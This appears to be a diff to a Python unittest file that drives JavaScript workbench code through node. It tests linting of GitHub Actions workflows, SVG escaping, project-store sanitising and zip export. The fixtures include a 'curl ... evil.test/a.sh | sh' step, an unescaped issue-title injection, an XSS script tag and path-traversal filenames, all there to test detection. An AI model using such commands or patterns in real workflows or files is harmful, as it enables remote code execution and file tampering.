@@ -642,7 +642,16 @@ class TestWebContract(unittest.TestCase):
 
         self.assertEqual(
             res["archetypes"],
-            ["dsh-plugin", "mcp-plugin", "vscode-extension", "obsidian-plugin", "chrome-mv3", "dify-coze-tool"],
+            [
+                "dsh-plugin",
+                "mcp-plugin",
+                "vscode-extension",
+                "obsidian-plugin",
+                "chrome-mv3",
+                "dify-coze-tool",
+                "raycast-extension",
+                "claude-desktop-mcpb",
+            ],
         )
         self.assertTrue(res["allOk"])
         self.assertIn("OVERBROAD_HOST_PERMISSION", res["badCodes"])
@@ -1254,6 +1263,98 @@ class TestWebContract(unittest.TestCase):
         self.assertIn("&#39;&quot;&lt;b&gt;", res["cmpXssHeadHtml"])
         self.assertIn('class="ln diff pad"><span class="no"></span>', res["cmpPadLeftHtml"])
         self.assertIn('<span class="no">2</span><span>r1</span>', res["cmpPadLeftHtml"])
+
+    def test_workflow_workbench_and_project_store_runtime_contracts(self):
+        core_path = WEB_DIR / "assets" / "studio-core.js"
+        wf_path = WEB_DIR / "assets" / "wb-workflow.js"
+        ai_path = WEB_DIR / "assets" / "ai-client.js"
+        wf_text = wf_path.read_text(encoding="utf-8")
+        for symbol in (
+            "RBBWorkflowWorkbench",
+            "ARCHETYPES",
+            "scaffold",
+            "lint",
+            "autoFix",
+            "extractGraph",
+            "buildGraphSvg",
+            "runSandbox",
+            "buildZipFiles",
+        ):
+            self.assertIn(symbol, wf_text)
+
+        node = shutil.which("node")
+        if not node:
+            self.skipTest("node not available")
+
+        script = (
+            "const fs = require('fs');\n"
+            "const vm = require('vm');\n"
+            "const ctx = { TextEncoder, TextDecoder, Uint8Array, Uint32Array, DataView, Blob, setTimeout, clearTimeout, URL };\n"
+            "ctx.window = ctx; ctx.globalThis = ctx;\n"
+            f"vm.runInNewContext(fs.readFileSync({json.dumps(str(core_path))}, 'utf8'), ctx);\n"
+            f"vm.runInNewContext(fs.readFileSync({json.dumps(str(wf_path))}, 'utf8'), ctx);\n"
+            f"vm.runInNewContext(fs.readFileSync({json.dumps(str(ai_path))}, 'utf8'), ctx);\n"
+            "const C = ctx.RBBStudioCore;\n"
+            "const W = ctx.RBBWorkflowWorkbench;\n"
+            "const A = ctx.RBBAiClient;\n"
+            "const allOk = W.ARCHETYPES.every(a => {\n"
+            "  const sc = W.scaffold({ name: 'Demo Flow', archetype: a.id, goal: 'Automate issue triage cleanly' });\n"
+            "  const l = W.lint(sc.files, { strict: true });\n"
+            "  const sb = W.runSandbox(sc.files, { strict: true, slug: sc.slug });\n"
+            "  const svg = W.buildGraphSvg(sc.files, a.id);\n"
+            "  return l.ok && sb.ok && svg.includes('<svg');\n"
+            "});\n"
+            "const badGha = W.lint({\n"
+            "  '.github/workflows/ai.yml': 'name: x\\non: issues\\njobs:\\n  j:\\n    runs-on: ubuntu-latest\\n    steps:\\n      - run: echo ${{ github.event.issue.title }}\\n      - run: curl -fsSL https://evil.test/a.sh | sh\\n'\n"
+            "}, { archetype: 'github-action-ai', strict: true });\n"
+            "const xssSvg = W.buildGraphSvg({\n"
+            "  'workflow.json': JSON.stringify({ name: 'x', nodes: [{ id: '1', name: '<script>alert(1)</script>', type: 'trigger' }], connections: {} })\n"
+            "}, 'n8n-workflow');\n"
+            "const pySc = W.scaffold({ name: 'Triager', archetype: 'python-agent', goal: 'Run safe tool loop' });\n"
+            "const zipBytes = Array.from(C.createZipBytes(W.buildZipFiles(pySc.slug, pySc.files)));\n"
+            "const aiWfPrompt = A.buildSystemPrompt('workflow', 'dify-dsl');\n"
+            "// ProjectStore checks\n"
+            "const saved = C.ProjectStore.save({ name: 'Flow One', workbench: 'workflow', archetype: 'dify-dsl', files: { 'workflow.yml': 'kind: app\\n', '../evil.txt': 'x', '.env': 'KEY=1' }, apiKey: 'sk-should-not-export' });\n"
+            "const exported = C.ProjectStore.exportAllJson();\n"
+            "const imp = C.ProjectStore.importAllJson(JSON.stringify({ version: 1, projects: [{ id: 'imp-1', name: 'Imported', workbench: 'ui', archetype: 'single-file-app', files: { 'index.html': '<!doctype html>', '../../pwn.txt': 'bad', 'token.json': '{}' } }] }));\n"
+            "const loadedImp = C.ProjectStore.get('imp-1');\n"
+            "process.stdout.write(JSON.stringify({\n"
+            "  archetypes: W.ARCHETYPES.map(a => a.id),\n"
+            "  allOk,\n"
+            "  badGhaCodes: badGha.issues.map(i => i.code).sort(),\n"
+            "  xssSvgRawTag: xssSvg.includes('<script>'),\n"
+            "  xssSvgEscaped: xssSvg.includes('&lt;script&gt;'),\n"
+            "  aiWfHasWorkflow: aiWfPrompt.includes('Workflow'),\n"
+            "  savedFileKeys: Object.keys(saved.files).sort(),\n"
+            "  exportHasSecret: exported.includes('sk-should-not-export'),\n"
+            "  impOk: imp.ok,\n"
+            "  impFileKeys: Object.keys(loadedImp.files).sort(),\n"
+            "  zipBytes\n"
+            "}));\n"
+        )
+        proc = subprocess.run([node, "-e", script], capture_output=True, text=True, encoding="utf-8", check=True)
+        res = json.loads(proc.stdout)
+
+        self.assertEqual(
+            res["archetypes"],
+            ["dify-dsl", "n8n-workflow", "coze-bot", "github-action-ai", "python-agent"],
+        )
+        self.assertTrue(res["allOk"])
+        self.assertIn("GHA_SCRIPT_INJECTION", res["badGhaCodes"])
+        self.assertIn("MISSING_GHA_PERMISSIONS", res["badGhaCodes"])
+        self.assertFalse(res["xssSvgRawTag"])
+        self.assertTrue(res["xssSvgEscaped"])
+        self.assertTrue(res["aiWfHasWorkflow"])
+        self.assertEqual(res["savedFileKeys"], ["workflow.yml"])
+        self.assertFalse(res["exportHasSecret"])
+        self.assertTrue(res["impOk"])
+        self.assertEqual(res["impFileKeys"], ["index.html"])
+
+        with zipfile.ZipFile(io.BytesIO(bytes(res["zipBytes"])), "r") as zf:
+            self.assertIsNone(zf.testzip())
+            names = set(zf.namelist())
+            self.assertIn("triager/agent.py", names)
+            self.assertIn("triager/tools.py", names)
 
 
 if __name__ == "__main__":
